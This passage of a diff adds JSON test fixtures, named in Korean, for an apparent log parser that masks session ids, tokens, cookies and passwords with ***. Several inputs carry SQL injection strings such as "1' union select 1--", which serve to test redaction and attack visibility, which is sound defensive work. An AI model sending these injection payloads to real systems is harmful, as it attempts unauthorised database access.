+    "expect": {
+      "query": "q={\"sid\":\"1' union select 1\"}",
+      "message": "{\"request_uri\":\"/a?q={\\\"sid\\\":\\\"1' union select 1\\\"}\",\"status\":200,\"sid\":\"***\",\"request_body\":\"{\\\"sid\\\":\\\"***\\\",\\\"pin\\\":\\\"***\\\"}\"}"
+    }
+  },
+  {
+    "name": "비밀값: 나뉘어 온 필드와 본문에 든 번호 이름의 특수문자가 든 값",
+    "source": {
+      "request_uri": "/a",
+      "status": 200,
+      "sid": "s:S3CRET.Lm+12/ab",
+      "request_body": "sid=S3CRET+a/b==&x=1",
+      "extra": "p=%7B%22sid%22%3A%22S3CRET%2B%2F%22%7D"
+    },
+    "expect": {
+      "original": {
+        "request_uri": "/a",
+        "status": 200,
+        "sid": "***",
+        "request_body": "sid=***&x=1",
+        "extra": "p=%7B%22sid%22%3A%22***%22%7D"
+      }
+    }
+  },
+  {
+    "name": "비밀값: 한 줄 로그에 이름과 따옴표를 붙여 적은 인증 헤더와 쿠키. 빈 값으로 끝난 참조 주소는 그대로 둔다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?token= HTTP/1.1\" 200 5 \"https://r.example/?token=\" \"curl/8\" auth=\"Bearer S3CRET\" rt=0.003 cookie=\"a=1; sess=S3CRET&x\" key=\"price list\" sid=\"s:S3CRET+/\" token=\"S3CRET"
+    },
+    "expect": {
+      "path": "/a",
+      "query": "token=",
+      "status": 200,
+      "user_agent": "curl/8",
+      "message": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?token= HTTP/1.1\" 200 5 \"https://r.example/?token=\" \"curl/8\" auth=\"***\" rt=0.003 cookie=\"***\" key=\"price list\" sid=\"***\" token=\"***"
+    }
+  },
+  {
+    "name": "비밀값: 나뉘어 온 필드의 글에 이름과 따옴표를 붙여 적은 값",
+    "source": {
+      "request_uri": "/a",
+      "status": 200,
+      "extra": "5\" auth=S3CRET, x=\"1\" pw=\"S3CRET 1&2\" b=2"
+    },
+    "expect": {
+      "original": {
+        "request_uri": "/a",
+        "status": 200,
+        "extra": "5\" auth=*** x=\"1\" pw=\"***\" b=2"
+      }
+    }
+  },
+  {
+    "name": "비밀값의 이름 뒤에 연 따옴표가 뒤의 매개변수에 든 공격을 숨기지 못한다",
+    "source": {
+      "request_uri": "/a?token=\"&id=1' union select 1--\"",
+      "status": 200
+    },
+    "expect": {
+      "query": "token=***&id=1' union select 1--\""
+    }
   }
 ]
